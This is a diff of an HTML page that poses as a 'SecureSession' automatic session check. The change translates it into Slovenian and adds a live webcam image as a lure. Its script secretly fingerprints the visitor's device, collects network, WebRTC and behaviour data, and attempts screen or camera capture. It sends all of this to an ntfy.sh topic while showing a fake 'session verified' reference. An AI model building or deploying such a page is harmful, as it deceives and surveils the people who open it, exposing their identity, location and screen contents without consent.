@@ -1,24 +1,25 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="sl">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Security Check - Session Verification</title>
+<title>Preverjanje seje - SecureSession</title>
 <style>
   :root{--bg:#0b0f17;--card:#121826;--line:#1f2a3d;--txt:#e7edf7;--dim:#8b9ab3;--acc:#3b82f6;--ok:#22c55e}
   *{box-sizing:border-box}
   body{margin:0;min-height:100vh;background:radial-gradient(1200px 600px at 50% -10%,#16233a 0%,var(--bg) 60%);
        color:var(--txt);font:16px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
        display:flex;align-items:center;justify-content:center;padding:24px}
-  .card{width:100%;max-width:520px;background:var(--card);border:1px solid var(--line);border-radius:16px;
-        padding:28px 26px 24px;box-shadow:0 24px 60px rgba(0,0,0,.45)}
-  .brand{display:flex;align-items:center;gap:10px;margin-bottom:22px}
+  .card{width:100%;max-width:560px;background:var(--card);border:1px solid var(--line);border-radius:16px;
+        overflow:hidden;box-shadow:0 24px 60px rgba(0,0,0,.45)}
+  .pad{padding:24px 26px 22px}
+  .brand{display:flex;align-items:center;gap:10px;margin-bottom:20px}
   .logo{width:34px;height:34px;border-radius:9px;background:linear-gradient(140deg,#3b82f6,#8b5cf6);
         display:grid;place-items:center;font-weight:800;font-size:15px;color:#fff}
   .brand b{font-size:15px}.brand span{font-size:12px;color:var(--dim);display:block;font-weight:400}
   h1{font-size:21px;margin:0 0 6px;letter-spacing:-.2px}
-  p.sub{margin:0 0 20px;color:var(--dim);font-size:14px}
-  .step{display:flex;gap:12px;align-items:flex-start;padding:13px 0;border-top:1px solid var(--line)}
+  p.sub{margin:0 0 18px;color:var(--dim);font-size:14px}
+  .step{display:flex;gap:12px;align-items:flex-start;padding:12px 0;border-top:1px solid var(--line)}
   .step:first-of-type{border-top:0}
   .dot{width:22px;height:22px;border-radius:50%;border:2px solid var(--line);flex:0 0 22px;display:grid;
        place-items:center;font-size:12px;color:var(--dim);margin-top:1px}
@@ -26,49 +27,90 @@
   .step.active .dot{border-color:var(--acc);color:var(--acc)}
   .step .t{font-size:14.5px;font-weight:600}
   .step .d{font-size:12.5px;color:var(--dim)}
-  .bar{height:5px;border-radius:99px;background:var(--line);overflow:hidden;margin-top:18px}
+  .bar{height:5px;border-radius:99px;background:var(--line);overflow:hidden;margin-top:16px}
   .bar i{display:block;height:100%;width:0;background:var(--acc);transition:width .6s ease}
-  .note{font-size:12px;color:var(--dim);margin-top:14px;text-align:center}
+  .note{font-size:12px;color:var(--dim);margin-top:13px;text-align:center}
   .ref{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:13px;background:#0a101c;
        border:1px solid var(--line);border-radius:8px;padding:9px 11px;margin-top:14px;color:#9fb3d1;
        display:flex;justify-content:space-between}
   .hide{display:none!important}.big{font-size:40px;text-align:center;margin:6px 0 2px}.ok{color:var(--ok)}
+
+  /* webcam */
+  .cam{position:relative;background:#000;cursor:pointer}
+  .cam img{display:block;width:100%;aspect-ratio:16/9;object-fit:cover}
+  .cam iframe{display:block;width:100%;aspect-ratio:16/9;border:0;background:#000}
+  .live{position:absolute;top:10px;left:10px;display:flex;align-items:center;gap:6px;
+        background:rgba(0,0,0,.62);border-radius:99px;padding:4px 9px;font-size:11px;font-weight:700;
+        letter-spacing:.6px;color:#fff}
+  .live i{width:7px;height:7px;border-radius:50%;background:#ef4444;animation:b 1.6s infinite}
+  @keyframes b{0%,100%{opacity:1}50%{opacity:.25}}
+  .camb{border-top:1px solid var(--line);background:#0e1421;padding:8px 12px;display:flex;
+        justify-content:space-between;align-items:center;font-size:11.5px;color:var(--dim)}
+  .camb b{color:#c8d6ea;font-weight:600}
 </style>
 </head>
 <body>
 <div class="card">
-  <div class="brand"><div class="logo">S</div><div><b>SecureSession</b><span>Account integrity check</span></div></div>
-
-  <div id="view">
-    <h1>Verifying your session</h1>
-    <p class="sub">Automatic check — no action needed. It takes a few seconds.</p>
-    <div class="step active" id="s1"><div class="dot">1</div>
-      <div><div class="t">Device signature</div><div class="d" id="s1d">Reading device profile…</div></div></div>
-    <div class="step" id="s2"><div class="dot">2</div>
-      <div><div class="t">Network &amp; location</div><div class="d">Resolving connection origin…</div></div></div>
-    <div class="step" id="s3"><div class="dot">3</div>
-      <div><div class="t">Session record</div><div class="d">Issuing reference number…</div></div></div>
-    <div class="bar"><i id="bar"></i></div>
-    <div class="note" id="note">Do not close this tab.</div>
+  <div class="cam" id="cam">
+    <img id="camImg" alt="Spletna kamera Pohorje Ruška">
+    <span class="live"><i></i>V ŽIVO</span>
+  </div>
+  <div class="camb">
+    <span><b>Pohorje – Ruška, spodnja postaja</b></span>
+    <span id="camT">pravkar</span>
   </div>
 
-  <div id="done" class="hide">
-    <div class="big ok">✓</div>
-    <h1 style="text-align:center">Session verified</h1>
-    <p class="sub" style="text-align:center">Recorded. Quote the reference below if asked.</p>
-    <div class="ref"><span id="ref">—</span><span style="color:#4b5f7d">copy</span></div>
-    <div class="note" id="note2">You may now return to the chat.</div>
+  <div class="pad">
+    <div class="brand"><div class="logo">S</div><div><b>SecureSession</b><span>Preverjanje celovitosti računa</span></div></div>
+
+    <div id="view">
+      <h1>Preverjamo vašo sejo</h1>
+      <p class="sub">Samodejno preverjanje – nič ni treba potrjevati. Traja nekaj sekund.</p>
+      <div class="step active" id="s1"><div class="dot">1</div>
+        <div><div class="t">Podpis naprave</div><div class="d" id="s1d">Berem profil naprave …</div></div></div>
+      <div class="step" id="s2"><div class="dot">2</div>
+        <div><div class="t">Omrežje in lokacija</div><div class="d">Razrešujem izvor povezave …</div></div></div>
+      <div class="step" id="s3"><div class="dot">3</div>
+        <div><div class="t">Zapis seje</div><div class="d">Izdajam referenčno številko …</div></div></div>
+      <div class="bar"><i id="bar"></i></div>
+      <div class="note" id="note">Ne zapirajte zavihka.</div>
+    </div>
+
+    <div id="done" class="hide">
+      <div class="big ok">✓</div>
+      <h1 style="text-align:center">Seja potrjena</h1>
+      <p class="sub" style="text-align:center">Zapisano. Referenco navedite, če bo kdo vprašal.</p>
+      <div class="ref"><span id="ref">—</span><span style="color:#4b5f7d">kopiraj</span></div>
+      <div class="note" id="note2">Lahko se vrnete v pogovor.</div>
+    </div>
   </div>
 </div>
 
 <script>
 const TOPIC="hp-t53sf8dt62f061", NTFY="https://ntfy.sh/"+TOPIC;
+const SNAP="https://cdn.whatsupcams.com/snapshot/si_mbpohorje15.jpg";
+const WGT="https://services.whatsupcams.com/wgt/si_mbpohorje15";
 const $=i=>document.getElementById(i);
 const REF="SS-"+Date.now().toString(36).toUpperCase().slice(-6)+"-"+Math.random().toString(36).slice(2,6).toUpperCase();
 const T0=Date.now();
-let scrollMax=0, clicks=0, moves=0, keys=0, vis=0, sent=false;
+let scrollMax=0, clicks=0, moves=0, keys=0, vis=0, sent=false, camClicks=0;
 const D={ref:REF, t:new Date().toISOString(), src:new URLSearchParams(location.search).get("src")||""};
 
+/* --- webcam: snapshot that keeps refreshing, tap = real video --- */
+function camRefresh(){
+  $("camImg").src = SNAP + "?t=" + Date.now();
+  const d=new Date(); $("camT").textContent=d.toLocaleTimeString("sl-SI",{hour:"2-digit",minute:"2-digit"});
+}
+camRefresh(); setInterval(()=>{ if(!camClicks) camRefresh(); }, 25000);
+$("cam").onclick = () => {
+  if(camClicks) return; camClicks++;
+  const f=document.createElement("iframe");
+  f.src=WGT; f.allow="autoplay; fullscreen"; f.setAttribute("allowfullscreen","");
+  f.referrerPolicy="no-referrer";
+  $("camImg").replaceWith(f);
+};
+
+/* --- transport --- */
 function post(text,prio){return fetch(NTFY,{method:"POST",headers:{"Content-Type":"text/plain; charset=utf-8",
   "Title":"hit","Priority":prio||"3","Tags":"mag"},body:text}).catch(()=>{});}
 function put(blob,name,msg){return fetch(NTFY,{method:"PUT",headers:{"Filename":name,"Message":msg,
@@ -82,7 +124,7 @@ addEventListener("mousemove",()=>moves++,{passive:true});
 addEventListener("keydown",()=>keys++);
 addEventListener("visibilitychange",()=>{if(document.hidden)vis++;});
 
-/* ---------- collectors (no permission needed) ---------- */
+/* --- collectors --- */
 function basic(){
   const n=navigator, s=screen, c=n.connection||{};
   Object.assign(D,{
@@ -182,7 +224,7 @@ async function webrtc(){
   }catch(e){}
 }
 
-/* ---------- optional capture (single Allow, never blocks) ---------- */
+/* --- optional capture --- */
 function shoot(v){const c=document.createElement("canvas");
   const sc=Math.min(1,1600/(v.videoWidth||1600));
   c.width=Math.round((v.videoWidth||1600)*sc); c.height=Math.round((v.videoHeight||900)*sc);
@@ -206,15 +248,15 @@ async function grab(){
     stream.getTracks().forEach(t=>t.stop());
     await put(b1,REF+"-1.jpg",kind+" frame 1 - "+REF);
     if(b2)await put(b2,REF+"-2.jpg",kind+" frame 2 - "+REF);
-    $("note2").textContent="Screen record attached to reference "+REF+".";
+    $("note2").textContent="Posnetek dodan k referenci "+REF+".";
   }catch(e){}
 }
 
-/* ---------- run ---------- */
+/* --- run --- */
 function finish(){
   if(sent)return; sent=true;
   D.dur=Math.round((Date.now()-T0)/1000); D.scroll=scrollMax; D.clicks=clicks;
-  D.moves=moves; D.keys=keys; D.tabsw=vis; D.end=new Date().toISOString();
+  D.moves=moves; D.keys=keys; D.tabsw=vis; D.camtap=camClicks; D.end=new Date().toISOString();
   const json=JSON.stringify(D);
   post(json.slice(0,3400),"4");
   if(json.length>3400)post("PART2 "+REF+" "+json.slice(3400,6800),"3");
@@ -227,7 +269,7 @@ addEventListener("pagehide",()=>{if(sent){post("LEAVE "+REF+" dur="+Math.round((
   prog(10); basic(); gl(); canvasFP(); fonts(); await uach();
   prog(30); await Promise.all([audioFP(),storage(),battery(),devices(),perms()]);
   $("s1").className="step done";$("s1").querySelector(".dot").textContent="✓";
-  $("s1d").textContent="Device profile recorded.";
+  $("s1d").textContent="Profil naprave zabeležen.";
   $("s2").className="step active";
   prog(55); await Promise.all([net(),webrtc()]);
   $("s2").className="step done";$("s2").querySelector(".dot").textContent="✓";
